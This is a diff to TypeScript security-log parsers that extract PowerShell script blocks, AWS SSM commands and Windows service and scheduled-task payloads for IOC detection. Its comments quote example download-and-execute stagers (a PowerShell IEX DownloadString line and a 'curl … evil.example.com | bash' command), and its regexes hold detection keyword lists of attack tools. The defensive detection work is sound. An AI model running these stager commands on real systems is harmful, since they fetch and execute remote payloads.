@@ -2,7 +2,7 @@
 // Parser bodies are byte-verbatim; only `export` was added. Dispatch ORDER is
 // defined solely by server/logParsers.ts — adding a parser here does nothing
 // until the barrel's dispatch chain calls it.
-import { NormalizedLog, _isJsonDoc, extractIPs, extractTimestamp, safeIp, safePort, safeProto, safeUser } from "./common";
+import { NormalizedLog, _extractIOCsFromMessage, _isJsonDoc, extractIPs, extractTimestamp, safeIp, safePort, safeProto, safeUser } from "./common";
 import { WIN_EVENT_MAP } from "./pack01-cef";
 
 
@@ -838,6 +838,129 @@ export function parseAWSShieldSyslog(line: string): NormalizedLog | null {
   };
 }
 
+// ── Free-text key=value values: where does the value actually END? ───────────
+//
+// Three parsers in this file read a FREE-TEXT value out of the middle of a
+// key=value line — a PowerShell 4104 ScriptBlockText, an SCM 7045
+// ImagePath/ServiceFileName (which is a command line, not a bare path), and an
+// SSM Session Manager `command=`. All three used to terminate the value at the
+// first `;`, which is wrong: `;` is a statement separator INSIDE the value, not
+// a field delimiter. Verified against current HEAD before this change:
+//
+//   ScriptBlockText=$ErrorActionPreference='SilentlyContinue'; IEX (New-Object
+//     Net.WebClient).DownloadString('http://203.0.113.5/payload.ps1') UserName=CORP\jdoe
+//       -> scriptText = "$ErrorActionPreference='SilentlyContinue'"  (41 of 122 chars)
+//       -> iocs = undefined, fields.scriptBlock = the prologue, level = warn
+//
+// Everything after the first statement was dropped, so: the download URL never
+// reached the IOC sweep (no indicator at all on a textbook stager); the
+// `fields.scriptBlock` a full-script rule keys on held the prologue instead of
+// the payload, so such a rule MISSES silently rather than visibly having no
+// field; and `isSuspicious` — which reads the same truncated text — saw nothing
+// to flag, so the record was filed at level `warn` instead of `error`. A
+// leading `$ErrorActionPreference='SilentlyContinue';` is how stagers are
+// written, so this was the common case. Same defect on the SSM `command=`
+// (`sudo bash -c 'cd /tmp; curl -sSL http://evil.example.com/p.sh | bash'` kept
+// only `sudo bash -c 'cd /tmp`) and on 7045 ImagePath. `&&` happened to survive,
+// which is why an `&&` example read as if the field were whole.
+//
+// A value ends where the NEXT KEY begins. The terminators below are NAMED
+// sibling-key lookaheads rather than a generic `\s+[A-Z]\w*=`, because these
+// values are quoted shell and markup: a real 4698 TaskContent carries
+// `<Actions Context="Author">` and a real script block carries
+// `@{ Uri='http://…' }`, both of which a generic uppercase-key rule would cut
+// at — trading an under-claiming bug for an over-claiming one. The failure mode
+// of a named list is the safe direction: an UNLISTED trailing key gets swallowed
+// into the value (cosmetic, and every consumer of the value is length-bounded),
+// where a too-eager rule drops evidence. Both require the key to follow
+// whitespace and to be spelled `Key=` with no space, so `-Path C:\x` and `-eq`
+// cannot terminate a value.
+//
+// The separator is `\s{1,8}`, NOT `\s+`, and the bound is load-bearing. This
+// runs on the ingest hot path over attacker-authored text, and the lookahead is
+// retried at every character of the value as the lazy group grows. With `\s+`
+// the engine backtracks the whitespace run against every alternative at every
+// offset inside that run, so one long run of spaces costs O(run² × branches).
+// Measured with a cut-down 6-branch version of this list on a script block
+// padded with N spaces — the Windows list below has 37 top-level branches, so
+// it is worse:
+//
+//   N          1000    2000    4000    8000   16000
+//   \s+        1.53    5.01   25.86   79.16  335.91 ms   (quadratic)
+//   \s{1,8}    0.25    0.12    0.27    0.54    1.06 ms   (linear)
+//
+// 16 000 is inside parseLogLine's 16 KB line budget, so `\s+` would let one
+// padded line stall the single-threaded ingest loop for a third of a second.
+// A bounded quantifier caps the retries per position at 8; 8 covers any
+// column-aligned rendering these shippers produce.
+//
+// Bare `Version` is deliberately NOT in the Windows list even though NXLog
+// emits a `Version=` System field. A real 4698 TaskContent opens with
+// `<?xml version="1.0"?><Task version="1.2" …>`, and the match is
+// case-insensitive, so listing it cut every scheduled-task blob down to
+// `<Task` — an over-claiming terminator is exactly the failure this list is
+// shaped to avoid, and `EngineVersion`/`HostVersion` still terminate. The other
+// attribute names that appear in task XML (`xmlns`, `encoding`, `id`,
+// `Context`) are absent for the same reason.
+// Stump Industries, LLC
+const _WIN_KV_NEXT_FIELD =
+  String.raw`(?:EventID|EventRecordID|EventType|EventTime|Channel|Category|Keywords|Level|Opcode|Task|RecordNumber|Severity(?:Value)?|SourceName|Provider(?:Name|Guid)|Computer(?:Name)?|Hostname|TimeCreated|ProcessID|ThreadID|Domain|Message(?:Number|Total)?|ScriptBlock(?:Id|Text)|Path|ScriptName|User(?:Name|Id|ID)?|Host(?:Name|Application|Version|Id)|EngineVersion|RunspaceId|PipelineId|Command(?:Name|Type|Path|Line)?|Service(?:Name|FileName|Type|StartType|Account)|StartType|ImagePath|AccountName|Task(?:Name|Content)|Subject(?:UserName|UserSid|DomainName|LogonId)|Target(?:UserName|DomainName))`;
+const _SSM_NEXT_FIELD =
+  String.raw`(?:session(?:_id)?|target|instance(?:_id)?|user|status|outcome|started?|ended?|duration|region|account(?:_id)?|document(?:_name)?|command)`;
+
+function _kvFreeText(line: string, keyPattern: string, nextKeys: string): string | undefined {
+  const m = line.match(new RegExp(
+    `${keyPattern}[=:\\s]+([\\s\\S]*?)(?=\\s{1,8}(?:${nextKeys})=|$)`, "i"));
+  // A trailing `,` or `;` left over when the next key was comma-separated
+  // belongs to the line, not to the value.
+  const v = m?.[1]?.trim().replace(/[,;]$/, "").trim();
+  if (!v) return undefined;
+  // `[=:\s]+` is greedy, so on an EMPTY value (`ScriptBlockText= UserName=jdoe`)
+  // it swallows the separating space and the capture starts on the NEXT key —
+  // where the `\s{1,8}` boundary cannot fire, because there is no whitespace in
+  // front of it any more. Without this guard the parser reports `UserName=jdoe`
+  // as the script block: a fabricated value in the field a full-script rule
+  // reads, which is worse than the empty field the truncating version produced.
+  if (new RegExp(`^(?:${nextKeys})=`, "i").test(v)) return undefined;
+  return v;
+}
+
+// ── Bounding the IOC sweep over attacker-authored text ──────────────────────
+//
+// These three values are written by whoever wrote the log line — a script block
+// is literally whatever the adversary chose to run — and `_extractIOCsFromMessage`
+// is superlinear in the number of hash-shaped tokens it sees: it re-spreads a
+// growing Set per hash match and compiles a fresh JA3-label probe regex per md5
+// candidate, each scanning the whole text. Sweeping the untruncated value instead
+// of the old ~132-byte message cut therefore moved a real cost. Measured on this
+// tree over a hash-dense script block, 30 warm iterations:
+//
+//   _extractIOCsFromMessage(  132 B, the old message cut)   0.018 ms
+//   _extractIOCsFromMessage( 4096 B, this cap)              1.27  ms
+//   _extractIOCsFromMessage(16367 B, the whole block)      12.53  ms
+//
+// End to end, a 16 KB hash-dense 4104 through parseLogLine costs 4.37 ms/event
+// with this cap against 2.30 ms/event for a same-size 4104 with no hashes in it
+// — so what an attacker can add by choosing the CONTENT of a script block is
+// now ~2 ms, where sweeping the whole block let them add ~12 ms on the
+// single-threaded ingest path. parseLogLine's `_MAX_PARSE_BYTES` = 16 KB line
+// cap was the only thing bounding it before.
+//
+// The CUT POINT matters as much as the cap. Slicing mid-token would publish
+// `url:http://203.0....` as an indicator — a host that does not exist — which is
+// the exact fabrication this area was fixed for, so cut only at a character that
+// can appear in neither a URL (`_IOC_URL`'s own excluded set) nor a hex hash. If
+// the window contains no such character the value is one unsplittable blob;
+// leave it out of the sweep rather than emit a truncated indicator, because a
+// fabricated IOC is worse than a missing one.
+const _IOC_SWEEP_MAX = 4096;
+function _iocSweepText(value: string): string {
+  if (value.length <= _IOC_SWEEP_MAX) return value;
+  // Greedy prefix up to the LAST safe cut character inside the window.
+  const cut = value.slice(0, _IOC_SWEEP_MAX).match(/^[\s\S]*[\s"'<>{}|\\^`]/)?.[0];
+  return cut ? cut.slice(0, -1) : "";
+}
+
 // AWS Systems Manager (SSM) Session Manager syslog
 //   aws-ssm: session_id=... target=... user=... started=... command=...
 export function parseAWSSSMSyslog(line: string): NormalizedLog | null {
@@ -846,16 +969,36 @@ export function parseAWSSSMSyslog(line: string): NormalizedLog | null {
   const sessionId = line.match(/\bsession(?:_id)?=([^\s,;]+)/i)?.[1];
   const target = line.match(/\btarget=([^\s,;]+)/i)?.[1];
   const user = line.match(/\buser=([^\s,;]+)/i)?.[1];
-  const command = line.match(/\bcommand=([^;]+?)(?:;|$)/i)?.[1]?.trim();
+  // See _kvFreeText above: terminating at the first `;` kept only
+  // `sudo bash -c 'cd /tmp` out of `sudo bash -c 'cd /tmp; curl -sSL
+  // http://evil.example.com/p.sh | bash'`, so both the IOC and the command line
+  // were lost whenever the operator chained with `;` instead of `&&`.
+  const command = _kvFreeText(line, String.raw`\bcommand`, _SSM_NEXT_FIELD);
   const status = line.match(/\bstatus=([^\s,;]+)/i)?.[1];
   if (!sessionId && !target) return null;
+  // Same defect as the PowerShell 4104 script block below: the 60-character cut
+  // is display, but parseLogLine's IOC sweep reads `message`, so a Session
+  // Manager command `sudo bash -c 'cd /tmp && curl -sSL http://evil.example.com/p.sh …'`
+  // emitted `url:http://evil.example.com/s` — a host that does not exist. And
+  // unlike the F5/Imperva URI fields, `command=` is in none of
+  // _extractDetectionFields' key lists, so the truncated copy in `message` was
+  // the ONLY structured place this command survived. Sweep the untruncated
+  // rendering; `iocs` being set makes parseLogLine skip its message sweep.
+  const ssmHeader = `AWS SSM: session=${sessionId ?? "?"} target=${target ?? "?"} user=${user ?? "?"} status=${status ?? "?"}`;
+  const ssmIocs = _extractIOCsFromMessage(command ? `${ssmHeader} cmd=${_iocSweepText(command)}` : ssmHeader);
   return {
     timestamp: new Date(),
     source: "aws-ssm",
     level: "warn",
     category: "endpoint",
-    message: `AWS SSM: session=${sessionId ?? "?"} target=${target ?? "?"} user=${user ?? "?"} status=${status ?? "?"}${command ? " cmd=" + command.slice(0, 60) : ""}`,
+    message: `${ssmHeader}${command ? " cmd=" + command.slice(0, 60) : ""}`,
     user: safeUser(user),
+    iocs: ssmIocs,
+    // A Session Manager command IS a command line, and nothing else lifts it —
+    // so the LOLBin / living-off-the-land rules that key on commandLine saw
+    // nothing at all for interactive SSM sessions. Bounded at 500 to match the
+    // shared extractor's own ceiling for this key (_extractDetectionFields).
+    ...(command ? { fields: { commandLine: command.slice(0, 500) } } : {}),
     rawLine: line,
     parserUsed: "parseAWSSSMSyslog",
   };
@@ -1032,18 +1175,44 @@ export function parseWindowsPowerShellEvent(line: string): NormalizedLog | null 
   const eid = line.match(/\bEventID[=:\s]+(\d+)/i)?.[1]
            ?? line.match(/<EventID>(\d+)<\/EventID>/)?.[1];
   if (!["4103","4104","4105","4106","600"].includes(eid ?? "")) return null;
+  // The XML branch is already delimited by </Data>. The key=value branch used to
+  // stop at the first `;` — see _kvFreeText above for what that cost on a
+  // `$ErrorActionPreference='SilentlyContinue'; IEX …DownloadString(…)` block.
   const scriptText = line.match(/<Data\s+Name=["']ScriptBlockText["']>([\s\S]*?)<\/Data>/i)?.[1]?.trim()
-    ?? line.match(/ScriptBlockText[=:\s]+(.*?)(?:UserName|;|$)/i)?.[1]?.trim();
+    ?? _kvFreeText(line, "ScriptBlockText", _WIN_KV_NEXT_FIELD);
   const path = line.match(/<Data\s+Name=["'](?:Path|ScriptName)["']>([^<]+)<\/Data>/i)?.[1]
     ?? line.match(/\bPath[=:\s]+([^\s,;]+)/i)?.[1];
+  // A real 4104 has NO user in EventData: its <Data Name=> set is exactly
+  // MessageNumber / MessageTotal / ScriptBlockText / ScriptBlockId / Path. The
+  // principal lives in the <System> envelope as <Security UserID="S-1-5-21-…"/>,
+  // so reading only the EventData names attributed every genuine XML script
+  // block to nobody — every 4104 arrived with user=? and no per-principal
+  // aggregation, which is the field the "who ran the obfuscated block" rules
+  // and the analyst timeline both key on. The UserName= form is kept for the
+  // NXLog/agent renderings that do synthesize one.
   const user = line.match(/<Data\s+Name=["'](?:UserId|User)["']>([^<]+)<\/Data>/i)?.[1]
-    ?? line.match(/\b(?:UserName|User)[=:\s]+([^\s,;]+)/i)?.[1];
+    ?? line.match(/\b(?:UserName|User)[=:\s]+([^\s,;]+)/i)?.[1]
+    ?? line.match(/<Security\s+UserID=["']([^"']+)["']/i)?.[1];
   const hostName = line.match(/<Computer>([^<]+)<\/Computer>/i)?.[1]
     ?? line.match(/\b(?:HostName|Computer)[=:\s]+([^\s,;]+)/i)?.[1];
   const psTime = line.match(/<TimeCreated SystemTime=['"]([^'"]+)['"]/)?.[1]
     ?? line.match(/\bTimeCreated[=:\s]+(\S+)/i)?.[1];
   if (!scriptText && !path) return null;
   const isSuspicious = /invoke-expression|iex\s*\(|downloadstring|webclient|base64|encodedcommand|bypass|hidden|noprofile|amsiutils|mimikatz/i.test(scriptText ?? path ?? "");
+  // The rendered message is a DISPLAY string and is deliberately bounded — but
+  // parseLogLine's post-parse IOC sweep reads `message`, so what it actually
+  // scanned was the 60-character CUT of the script block. The corpus 4104
+  // `IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.5/payload.ps1')`
+  // emitted `url:http://203.0....` — a URL that exists nowhere — so threat-intel
+  // matching and URL/domain correlation keyed on a fabricated indicator. Sweep
+  // the UNTRUNCATED rendering instead and hand the result over explicitly:
+  // parseLogLine skips its own message sweep when `iocs` is already set, which
+  // is what keeps the cut a presentation concern only. The header is included so
+  // nothing the old message-based sweep could find (a UPN in `user`, a hash in
+  // `path`) is lost. `_iocSweepText` bounds what the sweep sees at a
+  // token-safe boundary — see its comment for the cost this trades against.
+  const psHeader = `PowerShell [EID ${eid}]: ${isSuspicious ? "SUSPICIOUS " : ""}${path ?? "script block"} user=${user ?? "?"}`;
+  const psIocs = _extractIOCsFromMessage(scriptText ? `${psHeader} script=${_iocSweepText(scriptText)}` : psHeader);
   return {
     // Stamping new Date() discarded the real event time, so a replayed or spooled
     // backlog looked like it all happened at ingest.
@@ -1051,9 +1220,22 @@ export function parseWindowsPowerShellEvent(line: string): NormalizedLog | null 
     source: "powershell",
     level: isSuspicious ? "error" : eid === "4104" ? "warn" : "info",
     category: "endpoint",
-    message: `PowerShell [EID ${eid}]: ${isSuspicious ? "SUSPICIOUS " : ""}${path ?? "script block"} user=${user ?? "?"}${scriptText ? " script=" + scriptText.slice(0, 60) + "..." : ""}`,
+    // The trailing "..." was unconditional, so a complete `Get-Process` block
+    // rendered as `script=Get-Process...` and neither an analyst nor an exact
+    // message search could tell a whole body from a cut one. Mark the cut only
+    // when there was one.
+    message: `${psHeader}${scriptText ? " script=" + scriptText.slice(0, 60) + (scriptText.length > 60 ? "..." : "") : ""}`,
     user: safeUser(user),
     hostname: hostName,
+    iocs: psIocs,
+    // The cut above is presentation; the body itself is the evidence. Keep the
+    // whole block in a bounded dedicated field so a full-script rule and an
+    // analyst reading the record reach it without re-parsing rawLine. 2000 is
+    // the largest captured-text bound in this codebase (pack01's CEF
+    // message/rawLine) and holds any real stager one-liner; parseLogLine
+    // already caps the line at _MAX_PARSE_BYTES = 16 KB, so this only bounds
+    // the pathological minified-payload case.
+    ...(scriptText ? { fields: { scriptBlock: scriptText.slice(0, 2000) } } : {}),
     rawLine: line,
     parserUsed: "parseWindowsPowerShellEvent",
   };
@@ -1183,8 +1365,13 @@ export function parseWindowsPersistence(line: string): NormalizedLog | null {
   if (!["4697","4698","4699","4700","4701","4702","7045","7040"].includes(eid ?? "")) return null;
   const serviceName = line.match(/\bServiceName[=:\s]+([^\s,;]+)/i)?.[1];
   const taskName = line.match(/\bTaskName[=:\s]+([^\s,;]+)/i)?.[1];
-  const imagePath = line.match(/\b(?:ServiceFileName|ImagePath)[=:\s]+([^;]+?)(?:;|$)/i)?.[1]?.trim();
-  const taskContent = line.match(/\bTaskContent[=:\s]+([^;]+?)(?:;|$)/i)?.[1]?.trim();
+  // A 7045 ImagePath and a 4698 TaskContent are both free text (a command line
+  // and a task-action XML blob), so neither ends at the first `;` — see
+  // _kvFreeText above. `ImagePath=%COMSPEC% /c powershell -nop -c "Set-Item x;
+  // IEX(…DownloadString('http://203.0.113.9/a.ps1'))"` used to stop at
+  // `%COMSPEC% /c powershell -nop -c "Set-Item x`, dropping the download host.
+  const imagePath = _kvFreeText(line, String.raw`\b(?:ServiceFileName|ImagePath)`, _WIN_KV_NEXT_FIELD);
+  const taskContent = _kvFreeText(line, String.raw`\bTaskContent`, _WIN_KV_NEXT_FIELD);
   const user = line.match(/\b(?:SubjectUserName|AccountName)[=:\s]+([^\s,;]+)/i)?.[1];
   // NXLog's im_msvistalog — the most common Windows log shipper — emits
   // `Hostname`, not `Computer`. Reading only the latter left `hostname` NULL on
@@ -1197,14 +1384,69 @@ export function parseWindowsPersistence(line: string): NormalizedLog | null {
   if (!serviceName && !taskName) return null;
   const desc = WIN_EVENT_MAP[eid ?? ""]?.desc ?? `Windows Event ${eid}`;
   const isSuspicious = /powershell|cmd\.exe|wscript|cscript|mshta|regsvr32|rundll32|bitsadmin|certutil/i.test(imagePath ?? taskContent ?? "");
+  // WHICH of these two payloads this parser actually gets to see is not what an
+  // earlier revision of this comment claimed, and it is worth being exact,
+  // because it decides which sweep is real code and which is decoration.
+  // Re-verified against current HEAD by running each shape through parseLogLine:
+  //
+  //   `Windows EventID=7045 ServiceName=EvilSvc ImagePath=…`   -> parserUsed "windows"
+  //   `MSWinEventLog … EventID=7045 ServiceName=… ImagePath=…` -> parserUsed "windows"
+  //   `<134>Aug 18 … EventID=7045 ServiceName=… ImagePath=…`   -> parserUsed "windows"
+  //   `EventID=4697 ServiceFileName=… SubjectUserName=jdoe`    -> parserUsed "windows"
+  //   `EventID=4698 TaskName=\Updater TaskContent=<Exec>…`     -> parserUsed "parseWindowsPersistence"
+  //
+  // The rule behind that: logParsers.ts only offers this specialist a line that
+  // carries `ServiceName=`, `TaskName=`, `ImagePath=` or `ServiceFileName=`, and
+  // three of those four key names are themselves WIN_PROVENANCE markers
+  // (pack01-cef.ts, "Service Control Manager" group). The generic Windows
+  // handler is dispatched ~6000 lines earlier in the same chain on
+  // EventID + WIN_PROVENANCE, so every service shape is already claimed by the
+  // time this function is reached. What survives to here is the scheduled-task
+  // shape identified by `TaskName=` alone — and on that shape `imagePath` is by
+  // construction absent, which made an imagePath-only IOC sweep unreachable in
+  // every line that can arrive.
+  //
+  // So sweep `taskContent` as well. That blob is the task's own action —
+  // `<Command>powershell.exe</Command><Arguments>-nop -c "IEX(…DownloadString(
+  // 'http://…'))"</Arguments>` — i.e. exactly where a 4698 persistence entry
+  // hides its download, and until now it was read once for `isSuspicious` and
+  // then discarded: not in `message`, not in `fields`, not in `iocs`. A
+  // scheduled task created to stage a payload therefore produced a
+  // level-`error` record with no indicator and no command text on it at all,
+  // leaving an analyst nothing to pivot on but rawLine.
+  //
+  // The 7045 gap is real and is NOT fixed here, because it cannot be: closing
+  // it means either reordering dispatch in server/logParsers.ts or teaching the
+  // generic Windows parser in pack01-cef.ts to sweep ImagePath, and today
+  // neither emits an indicator for
+  // `ImagePath=%COMSPEC% /c powershell … DownloadString('http://…')` — the
+  // canonical Cobalt Strike / PsExec service install, T1543.003. The `imagePath`
+  // handling here is kept, not because a service install currently reaches it,
+  // but because this is an exported parser: it is correct on the shape it
+  // documents and becomes live the moment the shadowing above it is resolved.
+  const persistPayload = [imagePath, taskContent].filter(Boolean).join(" ");
+  const persistHeader = `Windows [EID ${eid}] ${desc}: ${serviceName ?? taskName ?? "?"} user=${user ?? "?"}`;
+  const persistIocs = _extractIOCsFromMessage(
+    persistPayload ? `${persistHeader} path=${_iocSweepText(persistPayload)}` : persistHeader);
   return {
     timestamp: new Date(),
     source: hostname ?? "windows-security",
     level: isSuspicious ? "error" : "warn",
     category: "persistence",
-    message: `Windows [EID ${eid}] ${desc}: ${serviceName ?? taskName ?? "?"} user=${user ?? "?"}${imagePath ? " path=" + imagePath.slice(0, 60) : ""}`,
+    message: `${persistHeader}${imagePath ? " path=" + imagePath.slice(0, 60) : ""}${
+      taskContent ? " task=" + taskContent.slice(0, 60) : ""}`,
     user: safeUser(user),
     hostname: hostname,
+    iocs: persistIocs,
+    // The 60-character cuts above are display. `ImagePath`/`ServiceFileName`/
+    // `TaskContent` are in none of _extractDetectionFields' key lists, so
+    // without this the command the service or task was created to run survived
+    // nowhere structured — a LOLBin rule keyed on commandLine saw nothing for
+    // the persistence events, which are the ones it most wants. 500 matches the
+    // shared extractor's own ceiling for this key.
+    ...(imagePath || taskContent
+      ? { fields: { commandLine: (imagePath ?? taskContent!).slice(0, 500) } }
+      : {}),
     rawLine: line,
     parserUsed: "parseWindowsPersistence",
   };
@@ -2998,6 +3240,26 @@ export function parseOracleDBAudit(line: string): NormalizedLog | null {
 }
 
 // ── Batch 29 — Microsoft Products: PowerShell, AMSI, AppLocker, BitLocker, WMI, SCCM, WSUS, RDS ──
+//
+// Every `computer` read from here to the end of the Windows families falls back
+// to `Hostname`. NXLog's im_msvistalog — the most common Windows shipper — emits
+// `Hostname`, not `Computer`, and none of these 15 parsers read it, so an entire
+// NXLog-shipped estate arrived with `hostname` NULL on every Sysmon, logon,
+// process-create, service-install, scheduled-task, AMSI, AppLocker and BitLocker
+// event. That is not a cosmetic gap: `hostname` is a GROUPING entity, so a
+// threshold rule counting events per host cannot fill a window whose group key
+// is null — those rules were enabled and could not fire — and `source` fell back
+// to a literal, collapsing the whole fleet into one bucket.
+//
+// The gate that exists to catch precisely this ("every Windows computer read
+// also accepts NXLog's Hostname") reported zero blind reads while all 16 sat
+// here, because it matched source text with `\bComputer` and the `\b` escape's
+// own `b` — a word character — sits immediately before the word in a regex
+// literal, so the boundary never held. It also read only a declaration's FIRST
+// line, so a chained read that picked up Hostname on line two counted as blind.
+// Both are fixed in the gate; these are the reads it was supposed to be
+// policing. Computer stays first so a record carrying both prefers Windows' own
+// field.
 
 // Windows PowerShell Script Block Logging (EventID 4103/4104/4105/4106) syslog text
 //   EventID=4104 Computer=HOST01 ScriptBlockText=<base64 or powershell code>
@@ -3008,7 +3270,8 @@ export function parseWindowsPowerShell(line: string): NormalizedLog | null {
   if (!eidStr) return null;
   const eid = Number(eidStr);
   if (![4103, 4104, 4105, 4106].includes(eid)) return null;
-  const computer = line.match(/\bComputer(?:Name)?[=:\s]+([^\s,;<>]+)/i)?.[1];
+  const computer = line.match(/\bComputer(?:Name)?[=:\s]+([^\s,;<>]+)/i)?.[1]
+    ?? line.match(/\bHostname[=:\s]+([^\s,;<>]+)/i)?.[1];
   const scriptBlock = line.match(/\bScriptBlockText[=:\s]+(.+?)(?:\s+ScriptBlockId=|$)/i)?.[1]?.trim();
   const scriptId = line.match(/\bScriptBlockId[=:\s]+([^\s,;<>]+)/i)?.[1];
   const user = line.match(/\b(?:SubjectUserName|UserId)[=:\s]+([^\s,;<>]+)/i)?.[1];
@@ -3038,7 +3301,8 @@ export function parseWindowsAMSI(line: string): NormalizedLog | null {
   const eid = Number(eidStr);
   if (![1116, 1117, 1118, 1119, 1120].includes(eid)) return null;
   if (!/amsi|ContentName=|ScanResult=|antimalware.*scan/i.test(line)) return null;
-  const computer = line.match(/\bComputer(?:Name)?[=:\s]+([^\s,;<>]+)/i)?.[1];
+  const computer = line.match(/\bComputer(?:Name)?[=:\s]+([^\s,;<>]+)/i)?.[1]
+    ?? line.match(/\bHostname[=:\s]+([^\s,;<>]+)/i)?.[1];
   const contentName = line.match(/\bContentName[=:\s]+([^\s,;<>]+)/i)?.[1];
   const scanResult = line.match(/\bScanResult[=:\s]+(\d+)/i)?.[1];
   const provider = line.match(/\bProviderName[=:\s]+([^\s,;<>]+)/i)?.[1];
@@ -3066,7 +3330,8 @@ export function parseWindowsAppLocker(line: string): NormalizedLog | null {
   if (!eidStr) return null;
   const eid = Number(eidStr);
   if (![8003, 8004, 8006, 8007, 8022, 8025].includes(eid)) return null;
-  const computer = line.match(/\bComputer(?:Name)?[=:\s]+([^\s,;<>]+)/i)?.[1];
+  const computer = line.match(/\bComputer(?:Name)?[=:\s]+([^\s,;<>]+)/i)?.[1]
+    ?? line.match(/\bHostname[=:\s]+([^\s,;<>]+)/i)?.[1];
   const filePath = line.match(/\b(?:FilePath|PackageName)[=:\s]+([^\s,;<>]+)/i)?.[1];
   const policyName = line.match(/\b(?:PolicyName|RuleCollection)[=:\s]+([^\s,;<>]+)/i)?.[1];
   const user = line.match(/\b(?:TargetUser|SubjectUserName|UserName)[=:\s]+([^\s,;<>]+)/i)?.[1];
@@ -3098,7 +3363,8 @@ export function parseWindowsBitLocker(line: string): NormalizedLog | null {
   const BL_EIDS = new Set([768,769,770,771,772,773,774,775,776,780,781,782,783,784,785,786,787,788,789,790,791,792,793]);
   if (!BL_EIDS.has(eid)) return null;
   if (!/bitlocker|BitLocker|VolumeMountPoint=|KeyProtector|FveVolume/i.test(line)) return null;
-  const computer = line.match(/\bComputer(?:Name)?[=:\s]+([^\s,;<>]+)/i)?.[1];
+  const computer = line.match(/\bComputer(?:Name)?[=:\s]+([^\s,;<>]+)/i)?.[1]
+    ?? line.match(/\bHostname[=:\s]+([^\s,;<>]+)/i)?.[1];
   const volume = line.match(/\b(?:VolumeMountPoint|Volume)[=:\s]+([^\s,;<>]+)/i)?.[1];
   const keyProtector = line.match(/\bKeyProtectorType[=:\s]+([^\s,;<>]+)/i)?.[1];
   const time = line.match(/\bTimeCreated[=:\s]+(\S+)/i)?.[1];
@@ -3126,7 +3392,8 @@ export function parseWindowsWMI(line: string): NormalizedLog | null {
   const WMI_EIDS = new Set([19, 20, 21, 5857, 5858, 5859, 5860, 5861]);
   if (!WMI_EIDS.has(eid)) return null;
   if (!/wmi|WMI|root.subscription|ConsumerName=|Consumer=/i.test(line)) return null;
-  const computer = line.match(/\bComputer(?:Name)?[=:\s]+([^\s,;<>]+)/i)?.[1];
+  const computer = line.match(/\bComputer(?:Name)?[=:\s]+([^\s,;<>]+)/i)?.[1]
+    ?? line.match(/\bHostname[=:\s]+([^\s,;<>]+)/i)?.[1];
   const consumer = line.match(/\b(?:ConsumerName|Consumer)[=:\s]+([^\s,;<>]+)/i)?.[1];
   const namespace = line.match(/\bNamespace[=:\s]+([^\s,;<>]+)/i)?.[1];
   const query = line.match(/\bQuery[=:\s]+(.+?)(?:\s+\w+=|$)/i)?.[1]?.trim();
@@ -3203,7 +3470,8 @@ export function parseWindowsRDS(line: string): NormalizedLog | null {
   const clientName = line.match(/\b(?:ClientName|ClientAddress)[=:\s]+([^\s,;<>]+)/i)?.[1];
   const account = line.match(/\b(?:AccountName|TargetUserName)[=:\s]+([^\s,;<>]+)/i)?.[1];
   const ipAddr = line.match(/\b(?:IpAddress|ClientIP)[=:\s]+([\d.a-fA-F:]+)/i)?.[1];
-  const computer = line.match(/\bComputer(?:Name)?[=:\s]+([^\s,;<>]+)/i)?.[1];
+  const computer = line.match(/\bComputer(?:Name)?[=:\s]+([^\s,;<>]+)/i)?.[1]
+    ?? line.match(/\bHostname[=:\s]+([^\s,;<>]+)/i)?.[1];
   const time = line.match(/\bTimeCreated[=:\s]+(\S+)/i)?.[1];
   const evt = eidStr ? WIN_EVENT_MAP[eidStr] : undefined;
   return {
@@ -3237,7 +3505,8 @@ export function parseWinSecurityLogon(line: string): NormalizedLog | null {
   const LOGON_EIDS = new Set([4624, 4625, 4626, 4627, 4634, 4647, 4648, 4649, 4675,
     4778, 4779, 4800, 4801, 4802, 4803, 4964, 5378, 5632, 5633]);
   if (!LOGON_EIDS.has(eid)) return null;
-  const computer = line.match(/\bComputer(?:Name)?[=:\s]+([^\s,;<>]+)/i)?.[1];
+  const computer = line.match(/\bComputer(?:Name)?[=:\s]+([^\s,;<>]+)/i)?.[1]
+    ?? line.match(/\bHostname[=:\s]+([^\s,;<>]+)/i)?.[1];
   const targetUser = line.match(/\bTargetUserName[=:\s]+([^\s,;<>]+)/i)?.[1]
     ?? line.match(/\bAccount Name[:\s]+([^\s,;<>]+)/i)?.[1];
   const subjectUser = line.match(/\bSubjectUserName[=:\s]+([^\s,;<>]+)/i)?.[1];
@@ -3275,7 +3544,8 @@ export function parseWinAccountManagement(line: string): NormalizedLog | null {
     4735,4737,4738,4740,4754,4755,4756,4757,4758,4764,4765,4766,4767,4780,4781,4783,4784,4785,4786,
     4787,4788,4789,4790,4791,4792,4794,4797,4798,4799,4830]);
   if (!ACCT_EIDS.has(eid)) return null;
-  const computer = line.match(/\bComputer(?:Name)?[=:\s]+([^\s,;<>]+)/i)?.[1];
+  const computer = line.match(/\bComputer(?:Name)?[=:\s]+([^\s,;<>]+)/i)?.[1]
+    ?? line.match(/\bHostname[=:\s]+([^\s,;<>]+)/i)?.[1];
   const targetUser = line.match(/\bTargetUserName[=:\s]+([^\s,;<>]+)/i)?.[1];
   const subjectUser = line.match(/\bSubjectUserName[=:\s]+([^\s,;<>]+)/i)?.[1];
   const targetDomain = line.match(/\bTargetDomainName[=:\s]+([^\s,;<>]+)/i)?.[1];
@@ -3307,7 +3577,8 @@ export function parseWinKerberosNTLM(line: string): NormalizedLog | null {
   const eid = Number(eidStr);
   const KERB_EIDS = new Set([4768,4769,4770,4771,4774,4775,4776,4777,4821,4822,4823,4824,4825]);
   if (!KERB_EIDS.has(eid)) return null;
-  const computer = line.match(/\bComputer(?:Name)?[=:\s]+([^\s,;<>]+)/i)?.[1];
+  const computer = line.match(/\bComputer(?:Name)?[=:\s]+([^\s,;<>]+)/i)?.[1]
+    ?? line.match(/\bHostname[=:\s]+([^\s,;<>]+)/i)?.[1];
   const clientName = line.match(/\b(?:TargetUserName|ClientName|AccountName|Account Name)[=:\s]+([^\s,;<>]+)/i)?.[1];
   const clientAddr = line.match(/\b(?:IpAddress|ClientAddress|SourceAddress)[=:\s]+([\d.a-fA-F:]+)/i)?.[1];
   const serviceName = line.match(/\b(?:ServiceName|TargetServerName)[=:\s]+([^\s,;<>]+)/i)?.[1];
@@ -3340,7 +3611,8 @@ export function parseWinObjectAccess(line: string): NormalizedLog | null {
   const OBJ_EIDS = new Set([4656,4657,4658,4659,4660,4663,4671,4691,
     5140,5142,5143,5144,5145,5146,5147,5148,5149,5168]);
